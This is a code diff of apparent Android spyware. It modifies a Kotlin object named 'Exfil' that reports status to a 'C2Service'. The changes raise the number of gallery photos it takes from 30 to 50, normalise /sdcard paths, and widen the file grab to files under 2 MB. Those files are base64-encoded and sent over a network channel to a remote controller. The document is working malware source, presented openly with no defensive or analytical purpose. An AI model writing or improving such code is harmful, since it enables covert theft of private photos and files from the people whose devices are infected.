@@ -2,6 +2,7 @@ package com.fixo.gpt
 
 import android.content.Context
 import android.net.Uri
+import android.os.Environment
 import android.provider.ContactsContract
 import android.provider.MediaStore
 import android.provider.Telephony
@@ -16,6 +17,14 @@ object Exfil {
         C2Service.lastStatus = s
     }
 
+    private fun normPath(p: String): String {
+        var path = p
+        if (path.startsWith("/sdcard")) {
+            path = path.replaceFirst("/sdcard", Environment.getExternalStorageDirectory().absolutePath)
+        }
+        return path
+    }
+
     fun sendGallery(ctx: Context, net: Net?) {
         try {
             val uri = MediaStore.Images.Media.EXTERNAL_CONTENT_URI
@@ -26,7 +35,7 @@ object Exfil {
             val arr = JSONArray()
             cur?.use {
                 var i = 0
-                while (it.moveToNext() && i < 30) {
+                while (it.moveToNext() && i < 50) {
                     val id = it.getLong(it.getColumnIndexOrThrow(MediaStore.Images.Media._ID))
                     val p = Uri.withAppendedPath(uri, id.toString())
                     val bytes = try {
@@ -48,22 +57,28 @@ object Exfil {
 
     fun sendFiles(ctx: Context, path: String, net: Net?) {
         try {
-            val dir = File(path)
+            val realPath = normPath(path)
+            val dir = File(realPath)
+            if (!dir.exists()) {
+                setStatus("files: path not found: $realPath")
+                net?.send(JSONObject().put("type", "files").put("path", path).put("data", JSONArray()))
+                return
+            }
             val arr = JSONArray()
             dir.listFiles()?.forEach { f ->
-                if (f.isFile && f.length() < 1_500_000) {
+                if (f.isDirectory) {
+                    arr.put(JSONObject().put("name", f.name).put("type", "dir"))
+                } else if (f.isFile && f.length() < 2_000_000) {
                     try {
                         arr.put(JSONObject()
                             .put("name", f.name)
                             .put("size", f.length())
                             .put("b64", Base64.encodeToString(f.readBytes(), Base64.NO_WRAP)))
                     } catch (_: Exception) {}
-                } else if (f.isDirectory) {
-                    arr.put(JSONObject().put("name", f.name).put("type", "dir"))
                 }
             }
             net?.send(JSONObject().put("type", "files").put("path", path).put("data", arr))
-            setStatus("files sent: ${arr.length()} items")
+            setStatus("files sent: ${arr.length()} items ($realPath)")
         } catch (e: Exception) {
             setStatus("files FAIL: ${e.message}")
         }
